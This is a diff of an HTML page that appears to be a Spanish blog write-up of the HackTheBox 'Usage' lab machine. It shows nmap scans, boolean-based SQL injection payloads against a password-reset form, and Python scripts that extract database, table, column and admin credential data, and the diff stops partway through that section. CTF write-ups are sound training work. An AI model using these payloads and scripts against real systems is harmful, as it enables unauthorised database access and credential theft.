@@ -3,7 +3,7 @@
 
 <head>
   <title>
-  Usage Machine - HackTheBox · Celero0 Blog
+  Usage Machine - HackTheBox · Celero0
 </title>
   <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -12,25 +12,26 @@
 
 
 
-<meta name="author" content="CeleroRKX">
-<meta name="description" content="Esta es una máquina Linux de nivel Fácil de la plataforma HackTheBox, en la cual se toca SQLi">
+<meta name="author" content="Celero0">
+<meta name="description" content="Writeup de Usage (HTB, Easy): SQLi boolean-based en la recuperación de contraseña, subida de archivos en Laravel para RCE y escalada abusando de un binario ejecutable con sudo.">
 <meta name="keywords" content="ciberseguridad, pentesting, hacking ético, HackTheBox, writeups, redes, eJPT, CWES">
 
 
 
-  <meta name="twitter:card" content="summary">
-  <meta name="twitter:title" content="Usage Machine - HackTheBox">
-  <meta name="twitter:description" content="Esta es una máquina Linux de nivel Fácil de la plataforma HackTheBox, en la cual se toca SQLi">
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="Usage Machine - HackTheBox">
+	<meta name="twitter:description" content="Writeup de Usage (HTB, Easy): SQLi boolean-based en la recuperación de contraseña, subida de archivos en Laravel para RCE y escalada abusando de un binario ejecutable con sudo.">
 
 <meta property="og:url" content="https://celero0.github.io/posts/usage/">
-  <meta property="og:site_name" content="Celero0 Blog">
-  <meta property="og:title" content="Usage Machine - HackTheBox">
-  <meta property="og:description" content="Esta es una máquina Linux de nivel Fácil de la plataforma HackTheBox, en la cual se toca SQLi">
-  <meta property="og:locale" content="es">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2026-01-28T05:30:45+00:00">
-    <meta property="article:modified_time" content="2026-01-28T05:30:45+00:00">
+	<meta property="og:site_name" content="Celero0">
+	<meta property="og:title" content="Usage Machine - HackTheBox">
+	<meta property="og:description" content="Writeup de Usage (HTB, Easy): SQLi boolean-based en la recuperación de contraseña, subida de archivos en Laravel para RCE y escalada abusando de un binario ejecutable con sudo.">
+	<meta property="og:locale" content="es">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2026-01-28T05:30:45+00:00">
+		<meta property="article:modified_time" content="2026-01-28T05:30:45+00:00">
+		<meta property="article:tag" content="SQLi">
 
 
 
@@ -39,13 +40,12 @@
 
 
 <link rel="preload" href="/fonts/fa-brands-400.woff2" as="font" type="font/woff2" crossorigin>
-<link rel="preload" href="/fonts/fa-regular-400.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="preload" href="/fonts/fa-solid-900.woff2" as="font" type="font/woff2" crossorigin>
 
 
   
   
-  <link rel="stylesheet" href="/css/coder.min.7931813641e92789c3090650cf34e053bf0a09b258f1e73ca3b5ba54e5c35b4f.css" integrity="sha256-eTGBNkHpJ4nDCQZQzzTgU78KCbJY8ec8o7W6VOXDW08=" crossorigin="anonymous" media="screen" />
+  <link rel="stylesheet" href="/css/coder.min.16f7bbed7652e8597bbf4d493d4cfeb530390c5091c198c43f69c7e5ca800928.css" integrity="sha256-Fve77XZS6Fl7v01JPUz&#43;tTA5DFCRwZjEP2nH5cqACSg=" crossorigin="anonymous" media="screen" />
 
 
 
@@ -55,7 +55,7 @@
   
     
     
-    <link rel="stylesheet" href="/css/coder-dark.min.c170d9bb5caa71f3db9a208ff97e771abf73c1f55b67a1df27ba5666cd49fa9b.css" integrity="sha256-wXDZu1yqcfPbmiCP&#43;X53Gr9zwfVbZ6HfJ7pWZs1J&#43;ps=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/css/coder-dark.min.7bae3723f236dac3024e7729da8f0d026ba33c06ce79d59f1f7a1811c81cd52c.css" integrity="sha256-e643I/I22sMCTncp2o8NAmujPAbOedWfH3oYEcgc1Sw=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -66,7 +66,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.940f835c40977fce2ddd2fd8c55eb94de7e488a3ba45c0396d26445901b77774.css" integrity="sha256-lA&#43;DXECXf84t3S/YxV65TefkiKO6RcA5bSZEWQG3d3Q=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.6c79b8e83d0b32cfb99cd7355c7f57a078b32621731fb08668537c483ba24252.css" integrity="sha256-bHm46D0LMs&#43;5nNc1XH9XoHizJiFzH7CGaFN8SDuiQlI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -87,7 +87,9 @@
 
 
 
+<link rel="preload" href="/fonts/site/atkinson-next.woff2" as="font" type="font/woff2" crossorigin>
 
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","author":{"@type":"Person","name":"Celero0","url":"https://celero0.github.io/"},"dateModified":"2026-01-28T05:30:45Z","datePublished":"2026-01-28T05:30:45Z","description":"Writeup de Usage (HTB, Easy): SQLi boolean-based en la recuperación de contraseña, subida de archivos en Laravel para RCE y escalada abusando de un binario ejecutable con sudo.","headline":"Usage Machine - HackTheBox","inLanguage":"es","keywords":"SQLI","mainEntityOfPage":"https://celero0.github.io/posts/usage/"}</script>
 
 </head>
 
@@ -97,20 +99,14 @@
 
 
 <body class="preload-transitions colorscheme-dark">
-  
-<div class="float-container">
-    <a id="dark-mode-toggle" class="colorscheme-toggle">
-        <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
-    </a>
-</div>
-
+  <a class="skip-link" href="#contenido">Saltar al contenido</a>
 
   <main class="wrapper">
     <nav class="navigation">
   <section class="container">
     
     <a class="navigation-title" href="https://celero0.github.io/">
-      Celero0 Blog
+      Celero0
     </a>
     
     
@@ -121,28 +117,44 @@
       <ul class="navigation-list">
         
           
+            
+            
             <li class="navigation-item">
-              <a class="navigation-link " href="/posts/">Writeups</a>
+              <a class="navigation-link  is-active" href="/posts/" aria-current="true">Writeups</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/labs/">Labs</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/projects/">Proyectos</a>
             </li>
           
+            
+            
             <li class="navigation-item">
               <a class="navigation-link " href="/about/">About</a>
             </li>
           
         
         
+        
+          <li class="navigation-item nav-toggle-item">
+            <button id="dark-mode-toggle" class="colorscheme-toggle nav-toggle" type="button" aria-label="Cambiar entre modo claro y oscuro">
+              <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
+            </button>
+          </li>
+        
       </ul>
     
   </section>
 </nav>
+<span id="contenido" tabindex="-1"></span>
 
 
     <div class="content">
@@ -152,9 +164,7 @@
       <header>
         <div class="post-title">
           <h1 class="title">
-            <a class="title-link" href="https://celero0.github.io/posts/usage/">
-              Usage Machine - HackTheBox
-            </a>
+            <a class="title-link" href="https://celero0.github.io/posts/usage/">Usage</a>
           </h1>
         </div>
         <div class="post-meta">
@@ -172,18 +182,48 @@
           </div>
           
           
+          <dl class="target-sheet">
+            <div><dt>Sistema</dt><dd>Linux</dd></div>
+            <div><dt>Dificultad</dt><dd><span class="diff diff-easy">Easy</span></dd></div>
+            <div><dt>Tipo</dt><dd>Máquina</dd></div>
+          </dl>
+          
+          
+          
+          
+          <ul class="post-tags" aria-label="Tags">
+            <li><a href="/tags/sqli/">SQLi</a></li>
+          </ul>
           
         </div>
       </header>
 
       <div class="post-content">
         
-        <hr>
-<ul>
-<li>Tags: #Machine #Linux #Easy #SQLI</li>
-</ul>
-<hr>
-<h1 id="introducción">
+        <details class="toc">
+    <summary>Contenido</summary>
+    <nav id="TableOfContents">
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+    <li><a href="#enumeración-servicio-http">Enumeración servicio HTTP</a></li>
+    <li><a href="#sqli-manual-con-python">SQLI manual con Python</a>
+      <ul>
+        <li><a href="#sqli-boolean">SQLi Boolean</a></li>
+        <li><a href="#obtener-base-de-datos">Obtener Base de datos</a></li>
+        <li><a href="#obtener-tablas">Obtener Tablas</a></li>
+        <li><a href="#obtener-las-columnas">Obtener las columnas</a></li>
+        <li><a href="#obtener-valores-de-columnas">Obtener valores de columnas</a></li>
+      </ul>
+    </li>
+    <li><a href="#crackeando-hash">Crackeando hash</a></li>
+    <li><a href="#explotando-file-upload">Explotando File upload</a></li>
+    <li><a href="#movimiento-lateral">Movimiento lateral</a></li>
+    <li><a href="#escalada-de-privilegios">Escalada de privilegios</a></li>
+  </ul>
+</nav>
+  </details>
+        <h1 id="introducción">
   Introducción
   <a class="heading-link" href="#introducci%c3%b3n">
     <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
@@ -201,13 +241,13 @@
   </a>
 </h1>
 <p>Realizamos un escaneo de puertos en la máquina víctima, encontrando el puerto <code>22</code> y  <code>80</code> abiertos.</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.129.5.224 -oG allPorts
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.129.5.224 -oG allPorts
 </span></span></code></pre></div><p>Para obtener mayor información acerca de los servicios y versiones, realizamos el siguiente escaneo</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80 -sCV 10.129.5.224 -oN portServices
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80 -sCV 10.129.5.224 -oN portServices
 </span></span></code></pre></div><p>Teniendo los siguientes resultados, viendo un redirect hacia <code>usage.htb</code></p>
-<img src="/images/Pasted image 20260126210320.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración Nmap" width="672" height="162" decoding="async" src="/images/Pasted image 20260126210320.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>añadimos el dominio en nuestro <code>/etc/hosts</code></p>
-<img src="/images/Pasted image 20260126210411.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración Nmap" width="358" height="74" loading="lazy" decoding="async" src="/images/Pasted image 20260126210411.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="enumeración-servicio-http">
   Enumeración servicio HTTP
   <a class="heading-link" href="#enumeraci%c3%b3n-servicio-http">
@@ -216,11 +256,11 @@
   </a>
 </h1>
 <p>Vemos la página principal, que tiene un <code>login</code>, <code>register</code>,<code>reset password</code> y <code>admin</code></p>
-<img src="/images/Pasted image 20260126210830.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="1246" height="412" loading="lazy" decoding="async" src="/images/Pasted image 20260126210830.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>En el apartado de <code>admin</code>, nos muestra un subdominio que debemos agregar en nuestro <code>/etc/hosts</code></p>
-<img src="/images/Pasted image 20260126210944.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="351" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260126210944.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>El subdominio <code>admin.usage.htb</code> nos muestra una página de login, la cual pide usuario y contraseña</p>
-<img src="/images/Pasted image 20260126211031.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="461" height="332" loading="lazy" decoding="async" src="/images/Pasted image 20260126211031.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h1 id="sqli-manual-con-python">
   SQLI manual con Python
   <a class="heading-link" href="#sqli-manual-con-python">
@@ -230,9 +270,9 @@
 </h1>
 <p>Probando entre las diferentes rutas, encontramos que <code>/forget-password</code> es vulnerable a #SQLI</p>
 <p>Vemos que la petición normal nos arroja como respuesta el mensaje <code>Email address does not match in our records!</code></p>
-<img src="/images/Pasted image 20260128000804.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLI manual con Python" width="1191" height="409" loading="lazy" decoding="async" src="/images/Pasted image 20260128000804.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Si mandamos una comilla en el parámetro <code>email</code>, nos devuelve un código 500 <code>SERVER ERROR</code></p>
-<img src="/images/Pasted image 20260128000845.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLI manual con Python" width="1082" height="405" loading="lazy" decoding="async" src="/images/Pasted image 20260128000845.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h2 id="sqli-boolean">
   SQLi Boolean
   <a class="heading-link" href="#sqli-boolean">
@@ -241,13 +281,13 @@
   </a>
 </h2>
 <p>Ahora probaremos el siguiente payload para ver si es vulnerable a un ataque booleano</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>1<span style="color:#f85149">&#39;</span>--+-
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>1<span style="color:#f85149">&#39;</span>--+-
 </span></span></code></pre></div><p>Teniendo como respuesta que acepta la petición</p>
-<img src="/images/Pasted image 20260128001034.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLi Boolean" width="581" height="292" loading="lazy" decoding="async" src="/images/Pasted image 20260128001034.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Ahora mandaremos lo mismo, pero con una igualdad errónea, buscando el mensaje de error</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>2<span style="color:#f85149">&#39;</span>--+-
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>2<span style="color:#f85149">&#39;</span>--+-
 </span></span></code></pre></div><p>y el mensaje de error es el que vimos anteriormente</p>
-<img src="/images/Pasted image 20260128001117.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLi Boolean" width="630" height="279" loading="lazy" decoding="async" src="/images/Pasted image 20260128001117.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Teniendo una respuesta diferente cuando la petición es exitosa y cuando no, es una vía potencial para realizar enumeración de la base de datos mediante SQLi Booleana</p>
 <h2 id="obtener-base-de-datos">
   Obtener Base de datos
@@ -257,14 +297,14 @@
   </a>
 </h2>
 <p>Para obtener el nombre de la base de datos tenemos el siguiente payload</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#a5d6ff">&#39; or substring(database(),1,1)=&#39;</span>a<span style="color:#f85149">&#39;</span>-- -
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#a5d6ff">&#39; or substring(database(),1,1)=&#39;</span>a<span style="color:#f85149">&#39;</span>-- -
 </span></span></code></pre></div><p>El cual nos mostrará el mensaje <code>We have</code>&hellip; cuando encontramos el carácter correcto</p>
 <p>Si probamos si el primer valor de el nombre de la base de datos es <code>a</code>, nos aparece un error, pero si probamos si el primer valor es <code>u</code>, nos devuelve el mensaje exitoso.</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or substring(database(),1,1)=&#39;</span>u<span style="color:#f85149">&#39;</span>--+-
-</span></span></code></pre></div><img src="/images/Pasted image 20260128001529.png" style="width:100%; height:auto; display:block; margin:auto;">
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or substring(database(),1,1)=&#39;</span>u<span style="color:#f85149">&#39;</span>--+-
+</span></span></code></pre></div><img alt="Captura de Usage Machine: Obtener Base de datos" width="589" height="346" loading="lazy" decoding="async" src="/images/Pasted image 20260128001529.png" style="width:100%; height:auto; display:block; margin:auto;">
 <p>Por tanto podemos realizar un script en python que itere los valores de posición y el de caracteres.</p>
 <p>Teniendo el siguiente script</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">string</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">os</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">re</span>
@@ -304,10 +344,10 @@
   </a>
 </h2>
 <p>Para obtener las tablas de la base de datos, tenemos el siguiente payload</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>table_name<span style="color:#ff7b72;font-weight:bold">)</span> from information_schema.tables where <span style="color:#79c0ff">table_schema</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;usage_blog&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>,1,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;a&#39;</span>--+-
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>table_name<span style="color:#ff7b72;font-weight:bold">)</span> from information_schema.tables where <span style="color:#79c0ff">table_schema</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;usage_blog&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>,1,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;a&#39;</span>--+-
 </span></span></code></pre></div><p>Al igual que con la base de datos, podemos realizar un script en Python que nos dé el nombre de todas las tablas.</p>
 <p>El siguiente script permite conseguir el nombre de todas las tablas de la base de datos anteriormente encontrada</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">string</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">os</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">re</span>
@@ -339,7 +379,7 @@
 </span></span><span style="display:flex;"><span>         print(box)
 </span></span><span style="display:flex;"><span>         <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Encontramos muchas tablas, pero la más interesante es la tabla <code>admin_users</code></p>
-<img src="/images/Pasted image 20260128010450.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="1225" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260128010450.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h2 id="obtener-las-columnas">
   Obtener las columnas
   <a class="heading-link" href="#obtener-las-columnas">
@@ -348,9 +388,9 @@
   </a>
 </h2>
 <p>Para obtener las columnas de la tabla <code>admin_users</code>, tenemos el siguiente payload</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>column_name<span style="color:#ff7b72;font-weight:bold">)</span> from information_schema.columns where <span style="color:#79c0ff">table_schema</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;usage_blog&#39;</span> and <span style="color:#79c0ff">table_name</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;admin_users&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>,1,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;a&#39;</span>--+-
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>column_name<span style="color:#ff7b72;font-weight:bold">)</span> from information_schema.columns where <span style="color:#79c0ff">table_schema</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;usage_blog&#39;</span> and <span style="color:#79c0ff">table_name</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;admin_users&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>,1,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;a&#39;</span>--+-
 </span></span></code></pre></div><p>El siguiente en Python script permite encontrar las columnas de la tabla <code>admin_users</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">string</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">os</span>
 </span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">re</span>
@@ -382,7 +422,7 @@
 </span></span><span style="display:flex;"><span>         print(box)
 </span></span><span style="display:flex;"><span>         <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Encontramos como columnas relevantes <code>username</code> y <code>password</code></p>
-<img src="/images/Pasted image 20260128011321.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="632" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128011321.png" style="width:100%; height:auto; display:block; margin:auto;">
 <h2 id="obtener-valores-de-columnas">
   Obtener valores de columnas
   <a class="heading-link" href="#obtener-valores-de-columnas">
@@ -392,9 +432,9 @@
 </h2>
 <p>Para obtener los valores de las columnas interesadas, en este caso <code>username</code> y <code>password</code>, tenemos el siguiente payload</p>
 <p><strong>NOTA:</strong> <code>BINARY</code> se utiliza para hacer que la petición de case-sensitive.</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>BINARY username, <span style="color:#a5d6ff">&#39;:&#39;</span>, BINARY password<span style="color:#ff7b72;font-weight:bold">)</span> from admin_users<span style="color:#ff7b72;font-weight:bold">)</span>,<span style="color:#ff7b72;font-weight:bold">{</span>pos<span style="color:#ff7b72;font-weight:bold">}</span>,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;{char}&#39;</span>--+-
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>or substring<span style="color:#ff7b72;font-weight:bold">((</span><span style="color:#ff7b72">select</span> group_concat<span style="color:#ff7b72;font-weight:bold">(</span>BINARY username, <span style="color:#a5d6ff">&#39;:&#39;</span>, BINARY password<span style="color:#ff7b72;font-weight:bold">)</span> from admin_users<span style="color:#ff7b72;font-weight:bold">)</span>,<span style="color:#ff7b72;font-weight:bold">{</span>pos<span style="color:#ff7b72;font-weight:bold">}</span>,1<span style="color:#ff7b72;font-weight:bold">)=</span><span style="color:#a5d6ff">&#39;{char}&#39;</span>--+-
 </span></span></code></pre></div><p>El siguiente script permite obtener los datos de <code>username</code> y <code>password</code>, los resultados aparecerán separados por dos puntos <code>:</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
